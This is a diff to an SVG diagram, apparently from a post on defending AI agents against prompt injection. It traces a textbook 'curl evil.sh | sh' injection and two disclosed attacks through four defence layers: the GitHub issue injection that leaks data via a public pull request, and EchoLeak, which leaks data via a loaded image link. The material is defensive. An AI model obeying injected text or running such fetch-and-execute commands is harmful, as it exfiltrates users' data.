@@ -1,6 +1,6 @@
 <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 960 540" role="img" aria-labelledby="hrn-02-injection-defence-title" aria-describedby="hrn-02-injection-defence-desc">
-<title id="hrn-02-injection-defence-title">Four layers stop a command, not a channel</title>
-<desc id="hrn-02-injection-defence-desc">Three rows across four purple layer columns: untrusted by default, deny-list hook, sandbox with no egress, permission gate, and an exit column. The textbook injection curl evil.sh | sh: the model asks to run it, no rule of the deny-list matches, the sandbox blocks it because the pipe character is refused, the permission gate is not reached, and it is contained. The GitHub MCP flow (Invariant Labs, 2025): issue text taken as orders, no command to match, no socket needed, the pull request not gated; the data leaves in red through a public pull request. EchoLeak (Aim Security, 2025): the injection got past the classifier, no command to match, no socket opened, no tool call to gate; the data leaves in red through a rendered image URL.</desc>
+<title id="hrn-02-injection-defence-title">These layers see commands, and not every channel</title>
+<desc id="hrn-02-injection-defence-desc">Three rows across four purple layer columns: untrusted by default, deny-list hook, permission gate, sandbox with no egress, and an exit column. The textbook injection curl evil.sh | sh: the model asks to run it, no pattern of the deny-list matches, the permission gate denies it because it is not listed, the sandbox is not reached, and nothing leaves. The GitHub flow (Invariant Labs, 2025): the issue text is obeyed, no command to match, the gate is often set to Always Allow, no command for the sandbox to limit; the data leaves in red through a public pull request. EchoLeak (Aim Security, 2025): the injection got past the classifier, no command to match, no tool call to ask about, no command to limit; the data leaves in red through an image link that the client loads.</desc>
 <style>
   :root {
     --hrn-bg: #FAFAF7;
@@ -136,16 +136,16 @@
 <marker id="hrn-02-injection-defence-arrow-red" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="10" markerHeight="10" markerUnits="userSpaceOnUse" orient="auto-start-reverse"><path d="M0,1 L10,5 L0,9 z" class="f-red"/></marker>
 </defs>
 <rect class="bg" data-fit="skip" x="0" y="0" width="960" height="540"/>
-<text x="40" y="48" class="t-title" data-w="525">Four layers stop a command, not a channel</text>
-<text x="40" y="76" class="t-subtitle" data-w="601">A textbook injection and two disclosed incidents, run through this post's four layers.</text>
+<text x="40" y="48" class="t-title" data-w="626">These layers see commands, and not every channel</text>
+<text x="40" y="76" class="t-subtitle" data-w="766">A textbook injection, and two attacks that researchers showed, against four layers as they are often set up.</text>
 <text x="232" y="136" class="t-label f-purple-ink b" data-w="70">untrusted</text>
 <text x="232" y="156" class="t-label f-purple-ink b" data-w="72">by default</text>
 <text x="376" y="136" class="t-label f-purple-ink b" data-w="63">deny-list</text>
 <text x="376" y="156" class="t-label f-purple-ink b" data-w="36">hook</text>
-<text x="520" y="136" class="t-label f-purple-ink b" data-w="61">sandbox</text>
-<text x="520" y="156" class="t-label f-purple-ink b" data-w="70">no egress</text>
-<text x="664" y="136" class="t-label f-purple-ink b" data-w="80">permission</text>
-<text x="664" y="156" class="t-label f-purple-ink b" data-w="32">gate</text>
+<text x="520" y="136" class="t-label f-purple-ink b" data-w="80">permission</text>
+<text x="520" y="156" class="t-label f-purple-ink b" data-w="32">gate</text>
+<text x="664" y="136" class="t-label f-purple-ink b" data-w="61">sandbox</text>
+<text x="664" y="156" class="t-label f-purple-ink b" data-w="70">no egress</text>
 <text x="808" y="136" class="t-label b" data-w="70">where the</text>
 <text x="808" y="156" class="t-label b" data-w="70">data goes</text>
 <text x="40" y="200" class="t-label b" data-w="129">textbook injection</text>
@@ -155,34 +155,35 @@
 <text x="244" y="224" class="t-label" data-w="53">to run it</text>
 <path d="M352,208 L373,208" class="flow" marker-end="url(#hrn-02-injection-defence-arrow)"/>
 <rect x="376" y="176" width="120" height="64" rx="8" class="card"/>
-<text x="388" y="200" class="t-label" data-w="47">no rule</text>
+<text x="388" y="200" class="t-label" data-w="70">no pattern</text>
 <text x="388" y="224" class="t-label" data-w="58">matches</text>
 <path d="M496,208 L517,208" class="flow" marker-end="url(#hrn-02-injection-defence-arrow)"/>
 <rect x="520" y="176" width="120" height="64" rx="8" class="f-red-soft s-red-line w1"/>
-<text x="532" y="200" class="t-label f-red-ink" data-w="57">blocked:</text>
-<text x="532" y="224" class="t-label f-red-ink" data-w="66">'|' refused</text>
+<text x="532" y="200" class="t-label f-red-ink" data-w="67">not listed:</text>
+<text x="532" y="224" class="t-label f-red-ink" data-w="46">denied</text>
 <rect x="664" y="176" width="120" height="64" rx="8" class="card"/>
 <text x="676" y="200" class="t-note" data-w="22">not</text>
 <text x="676" y="224" class="t-note" data-w="54">reached</text>
 <rect x="808" y="176" width="112" height="64" rx="8" class="card"/>
-<text x="820" y="200" class="t-label" data-w="67">contained</text>
-<text x="40" y="296" class="t-label b" data-w="124">GitHub MCP flow</text>
+<text x="820" y="200" class="t-label" data-w="51">nothing</text>
+<text x="820" y="224" class="t-label" data-w="43">leaves</text>
+<text x="40" y="296" class="t-label b" data-w="86">GitHub flow</text>
 <text x="40" y="320" class="t-note" data-w="136">Invariant Labs, 2025</text>
 <rect x="232" y="272" width="120" height="64" rx="8" class="card"/>
 <text x="244" y="296" class="t-label" data-w="65">issue text</text>
-<text x="244" y="320" class="t-label" data-w="104">taken as orders</text>
+<text x="244" y="320" class="t-label" data-w="65">is obeyed</text>
 <path d="M352,304 L373,304" class="flow" marker-end="url(#hrn-02-injection-defence-arrow)"/>
 <rect x="376" y="272" width="120" height="64" rx="8" class="card"/>
 <text x="388" y="296" class="t-label" data-w="88">no command</text>
 <text x="388" y="320" class="t-label" data-w="60">to match</text>
 <path d="M496,304 L517,304" class="flow" marker-end="url(#hrn-02-injection-defence-arrow)"/>
 <rect x="520" y="272" width="120" height="64" rx="8" class="card"/>
-<text x="532" y="296" class="t-label" data-w="65">no socket</text>
-<text x="532" y="320" class="t-label" data-w="51">needed</text>
+<text x="532" y="296" class="t-label" data-w="77">often set to</text>
+<text x="532" y="320" class="t-label" data-w="88">Always Allow</text>
 <path d="M640,304 L661,304" class="flow" marker-end="url(#hrn-02-injection-defence-arrow)"/>
 <rect x="664" y="272" width="120" height="64" rx="8" class="card"/>
-<text x="676" y="296" class="t-label" data-w="79">pull request</text>
-<text x="676" y="320" class="t-label" data-w="65">not gated</text>
+<text x="676" y="296" class="t-label" data-w="88">no command</text>
+<text x="676" y="320" class="t-label" data-w="46">to limit</text>
 <path d="M784,304 L805,304" class="s-red w15 nofill" marker-end="url(#hrn-02-injection-defence-arrow-red)"/>
 <rect x="808" y="272" width="112" height="64" rx="8" class="f-red-soft s-red-line w1"/>
 <text x="820" y="296" class="t-label f-red-ink" data-w="69">public pull</text>
@@ -198,15 +199,15 @@
 <text x="388" y="416" class="t-label" data-w="60">to match</text>
 <path d="M496,400 L517,400" class="flow" marker-end="url(#hrn-02-injection-defence-arrow)"/>
 <rect x="520" y="368" width="120" height="64" rx="8" class="card"/>
-<text x="532" y="392" class="t-label" data-w="65">no socket</text>
-<text x="532" y="416" class="t-label" data-w="51">opened</text>
+<text x="532" y="392" class="t-label" data-w="74">no tool call</text>
+<text x="532" y="416" class="t-label" data-w="84">to ask about</text>
 <path d="M640,400 L661,400" class="flow" marker-end="url(#hrn-02-injection-defence-arrow)"/>
 <rect x="664" y="368" width="120" height="64" rx="8" class="card"/>
-<text x="676" y="392" class="t-label" data-w="74">no tool call</text>
-<text x="676" y="416" class="t-label" data-w="48">to gate</text>
+<text x="676" y="392" class="t-label" data-w="88">no command</text>
+<text x="676" y="416" class="t-label" data-w="46">to limit</text>
 <path d="M784,400 L805,400" class="s-red w15 nofill" marker-end="url(#hrn-02-injection-defence-arrow-red)"/>
 <rect x="808" y="368" width="112" height="64" rx="8" class="f-red-soft s-red-line w1"/>
-<text x="820" y="392" class="t-label f-red-ink" data-w="61">rendered</text>
-<text x="820" y="416" class="t-label f-red-ink" data-w="75">image URL</text>
-<text x="40" y="504" class="t-note" data-w="554">Count every tool that can publish as egress, and put it behind the permission gate.</text>
+<text x="820" y="392" class="t-label f-red-ink" data-w="69">image link</text>
+<text x="820" y="416" class="t-label f-red-ink" data-w="46">loaded</text>
+<text x="40" y="504" class="t-note" data-w="675">Count every tool that can publish as egress, and put it behind the permission gate or make it narrow.</text>
 </svg>
